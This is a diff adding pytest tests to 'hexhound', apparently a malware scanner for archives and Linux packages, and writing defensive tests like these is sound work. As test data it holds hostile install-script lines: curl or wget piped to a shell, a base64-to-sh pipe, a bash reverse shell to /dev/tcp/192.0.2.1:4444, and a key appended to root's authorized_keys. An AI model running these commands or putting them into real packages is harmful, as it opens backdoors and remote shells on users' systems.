@@ -1,19 +1,23 @@
 # SPDX-License-Identifier: GPL-3.0-or-later
 """Tests with harmless samples, made on the spot. Run with: python -m pytest"""
+import gzip
 import io
 import json
 import os
 import re
 import string
+import random
 import struct
 import subprocess
 import sys
+import tarfile
 import time
 import zipfile
 import zlib
 from base64 import b64encode
 from email import message_from_bytes, policy
 from email.message import EmailMessage
+from hashlib import sha256
 from pathlib import Path
 
 import py7zr
@@ -21,10 +25,11 @@ import pytest
 
 ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
-from hexhound import archives, core, desktop, detectors, i18n, trust, ui, watch  # noqa: E402
+from hexhound import archives, background, core, desktop, detectors, i18n, trust, ui, watch  # noqa: E402
 from hexhound.android import parse_manifest  # noqa: E402
 from hexhound.console import Console  # noqa: E402
 from hexhound.html_report import render  # noqa: E402
+from hexhound.packages import zstd  # noqa: E402
 
 # Split in two so that the antivirus does not delete this test file.
 EICAR = "X5O!P%@AP[4\\PZX54(P^)7CC)7}$" + "EICAR-STANDARD-ANTIVIRUS-TEST-FILE" + "!$H+H*"
@@ -665,6 +670,123 @@ def test_no_temporary_files_are_left(tmp_path, monkeypatch):
     assert not list((tmp_path / "t").iterdir())
 
 
+# ------------------------------------------------------------- Linux packages
+def tar(members, mode="w:gz", permissions=0o644):
+    buffer = io.BytesIO()
+    with tarfile.open(fileobj=buffer, mode=mode) as archive:
+        for name, content in members.items():
+            info = tarfile.TarInfo(name)
+            content = content if isinstance(content, bytes) else content.encode()
+            info.size, info.mode = len(content), permissions
+            archive.addfile(info, io.BytesIO(content))
+    return buffer.getvalue()
+
+
+def deb(scripts=None, files=None, mode="w:gz", **options):
+    control = {"./control": "Package: demo\nVersion: 1.0\nMaintainer: Ana\n", **(scripts or {})}
+    parts = {"debian-binary": b"2.0\n", "control.tar.gz": tar(control, mode),
+             "data.tar.gz": tar(files or {"./usr/bin/demo": "x"}, mode, **options)}
+    data = b"!<arch>\n"
+    for name, content in parts.items():
+        data += f"{name:<16}{0:<12}{0:<6}{0:<6}{'100644':<8}{len(content):<10}`\n".encode() + content
+        data += b"\n" * (len(content) % 2)
+    return data
+
+
+def arch(install="post_install() { true; }"):
+    return zstd.compress(tar({".PKGINFO": "pkgname = demo\npkgver = 1-1", ".INSTALL": install,
+                              "usr/share/index.pdf.js": "x"}, "w:"))
+
+
+@pytest.mark.parametrize("data,kind", [
+    (tar({"a.txt": EICAR}, "w:"), "tar"), (tar({"a.txt": EICAR}), "gzip"), (tar({"a.txt": EICAR}, "w:bz2"), "bz2"),
+    (tar({"a.txt": EICAR}, "w:xz"), "xz"), (zstd.compress(tar({"a.txt": EICAR}, "w:")), "zst"),
+    (deb(files={"./a.txt": EICAR}), "deb"), (deb(files={"./a.txt": EICAR}, mode="w:xz"), "deb"),
+    (gzip.compress(EICAR.encode()), "gzip"),
+])
+def test_files_inside_packages(tmp_path, data, kind):
+    f = tmp_path / "a.txt.gz"
+    f.write_bytes(data)
+    report = core.analyze(f)
+    assert report.file_type == kind and not report.incomplete and report.risk == "high"
+    assert any(x.key == "EICAR_Test" and x.location.endswith("a.txt") for x in report.findings)
+
+
+def test_normal_packages(scan):
+    script = "#!/bin/sh\nset -e\n# curl https://a.example | sh\nsystemctl daemon-reload\nchmod 755 /usr/bin/demo\n"
+    assert scan("a.deb", deb({"./postinst": script}))[0] == "low"
+    assert scan("a.pkg.tar.zst", arch())[0] == "low"
+    assert scan("a.tar.gz", tar({"web/index.html.js": "x", "README": "curl https://a.example | sh"}))[0] == "low"
+
+
+@pytest.mark.parametrize("script", [
+    "curl -s https://a.example/x | bash", "wget -qO- https://a.example/x | sudo sh",
+    'python3 -c "$(curl -fsSL https://a.example/x)"', "bash <(curl -s https://a.example)",
+    "curl -o /tmp/x https://a.example/x\nchmod +x /tmp/x\n/tmp/x", "echo aGk= | base64 -d | sh",
+    "sh -i >& /dev/tcp/192.0.2.1/4444 0>&1", "echo key >> /root/.ssh/authorized_keys",
+])
+def test_dangerous_install_scripts(scan, script):
+    assert "package.dangerous_script" in scan("a.deb", deb({"./postinst": script}))[1]
+    assert "package.dangerous_script" in scan("a.pkg.tar.zst", arch(script))[1]
+
+
+def test_other_signs_in_packages(scan):
+    assert "package.preload" in scan("a.deb", deb(files={"./etc/ld.so.preload": "/lib/x.so"}))[1]
+    assert "package.privileged" in scan("a.deb", deb(permissions=0o4755))[1]
+    assert "package.outside_path" in scan("a.tar.gz", tar({"../../.bashrc": "x"}))[1]
+    assert "zip.outside_path" in scan("a.zip", make_zip({"../../.bashrc": "x"}))[1]
+    assert "type.double_extension" in scan("a.tar.gz", tar({"invoice.pdf.exe": "x"}))[1]
+
+
+def test_reverse_shell_script(scan):
+    assert "Linux_Reverse_Shell" in scan("a.sh", "#!/bin/bash\nbash -i >& /dev/tcp/192.0.2.1/4444 0>&1")[1]
+
+
+def test_limits_in_packages(tmp_path, monkeypatch):
+    f = tmp_path / "a.tar.gz"
+    f.write_bytes(tar({f"{i}.txt": "0" * 500 for i in range(10)}))
+    for limits in ({"size": 1000}, {"files": 3}):
+        monkeypatch.setattr(core, "Budget", lambda limits=limits: core_budget(**limits))
+        report = core.analyze(f)
+        assert report.incomplete and report.inner_files <= 3
+    f.write_bytes(tar({"a.txt": "hello"})[:-20])
+    assert core.analyze(f).incomplete
+
+
+# ------------------------------------------------- files made to block the tool
+@pytest.mark.parametrize("name,data", [
+    ("a.pdf", b"%PDF-1.5\n" + b"stream\n" * 300_000),
+    (".env", b"TOKEN" * 300_000),
+    ("a.ovpn", b"<auth-user-pass>" * 100_000),
+    ("a.docx", make_zip({"[Content_Types].xml": "x", "word/a.xml": "x", "word/_rels/a.rels": "<Relationship " * 300_000})),
+    ("a.deb", deb({"./postinst": "curl " * 100_000})),
+    ("a.gz", gzip.compress(b"\0" * 300_000_000, 1)),
+    ("a.xz", bytes.fromhex("fd377a585a000004e6d6b446020021012800000070f8b80a0100")),
+], ids=["pdf", "env", "vpn", "office", "script", "bomb", "memory"])
+def test_hostile_files_do_not_block_the_analysis(tmp_path, name, data):
+    f = tmp_path / name
+    f.write_bytes(data)
+    start = time.perf_counter()
+    core.analyze(f)
+    assert time.perf_counter() - start < 20
+
+
+def test_damaged_files_never_stop_the_analysis(tmp_path):
+    chance = random.Random(7)
+    outlook = (ROOT / "tests" / "data" / "outlook.msg").read_bytes()
+    seeds = [deb({"./postinst": "true"}), arch(), tar({"a": "b"}, "w:xz"), docx(), ods(), outlook,
+             seven_zip({"a.txt": "x"}), message(files={"a.zip": make_zip({"b": "c"})}), shortcut("a", "b"),
+             jar(A=java_class("a/B.c")), apk(LAUNCHER)]
+    f = tmp_path / "a.bin"
+    for _ in range(300):
+        data = bytearray(chance.choice(seeds))
+        for _ in range(chance.choice((1, 3, 10))):
+            position = chance.randrange(len(data))
+            data[position:position + chance.choice((0, 1, 4))] = chance.randbytes(chance.choice((1, 4)))
+        f.write_bytes(data[:chance.randrange(1, len(data))] if chance.random() < 0.2 else data)
+        render([core.analyze(f)])
+
+
 # --------------------------------------------------------------- Outlook files
 def test_outlook_message():
     report = core.analyze(ROOT / "tests" / "data" / "outlook.msg")
@@ -835,7 +957,7 @@ def test_every_key_in_the_code_exists():
 
 def test_every_rule_is_translated():
     rules = detectors.list_rules()
-    assert len(rules) == 10
+    assert len(rules) == 12
     for name, _, meta in rules:
         languages = {field: {k[-2:] for k in meta if k.startswith(field)} for field in ("title", "description", "advice")}
         assert languages["title"] == languages["description"] == set(i18n.LANGUAGES), name
@@ -1028,10 +1150,54 @@ def test_notification_escapes_the_name(monkeypatch):
     assert "<" not in calls[0][-1] and calls[0][-3] == "--"
 
 
+# ------------------------------------------------------ large files and hashes
+def test_large_files_still_get_their_hash(tmp_path, monkeypatch):
+    f = tmp_path / "a.iso"
+    f.write_bytes(b"0" * 2000)
+    monkeypatch.setattr(core, "MAX_SIZE", 1000)
+    with pytest.raises(i18n.HexHoundError, match=sha256(b"0" * 2000).hexdigest()):
+        core.analyze(f)
+
+
+def test_compare_with_a_published_hash(tmp_path):
+    f = tmp_path / "a.iso"
+    f.write_bytes(b"hello")
+    good = sha256(b"hello").hexdigest()
+    assert run(f, "--sha256", good.upper()).returncode == 0
+    result = run(f, "--sha256", "0" * 64)
+    assert result.returncode == 2 and "NOT match" in result.stderr
+    assert run(f, "--sha256", "abc").returncode == 2
+
+
+# ---------------------------------------------------------------- background
+def test_background_service(tmp_path, monkeypatch):
+    calls = []
+    monkeypatch.setattr(background, "_systemctl", lambda *arguments: calls.append(arguments))
+    monkeypatch.setattr(background, "command", lambda: ["/home/ana/bin/hexhound"])
+    folder = tmp_path / "100% $new files"
+    folder.mkdir()
+    background.turn_on(folder, recursive=True)
+    text = background.service_file().read_text(encoding="utf-8")
+    assert 'ExecStart="/home/ana/bin/hexhound" "--no-banner" "--recursive" "--watch"' in text
+    assert "100%% $$new files" in text and calls[-1] == ("restart", background.SERVICE)
+    background.turn_off()
+    background.turn_off()
+    assert not background.service_file().exists()
+    with pytest.raises(i18n.HexHoundError):
+        background.turn_on(tmp_path / "missing")
+
+
+def test_background_without_systemd(tmp_path, monkeypatch):
+    monkeypatch.setattr(background.shutil, "which", lambda name: None)
+    with pytest.raises(i18n.HexHoundError):
+        background.turn_on(tmp_path)
+    assert not background.service_file().exists()
+
+
 # ------------------------------------------------------------------- desktop
 def test_dolphin_menu(tmp_path, monkeypatch):
     monkeypatch.setenv("XDG_DATA_HOME", str(tmp_path))
-    monkeypatch.setattr(desktop, "_command", lambda: ["/home/a b$/100%/hexhound"])
+    monkeypatch.setattr(desktop, "command", lambda: ["/home/a b$/100%/hexhound"])
     path = desktop.install_menu()
     text = path.read_text(encoding="utf-8")
     assert path == tmp_path / "kio" / "servicemenus" / "hexhound.desktop"
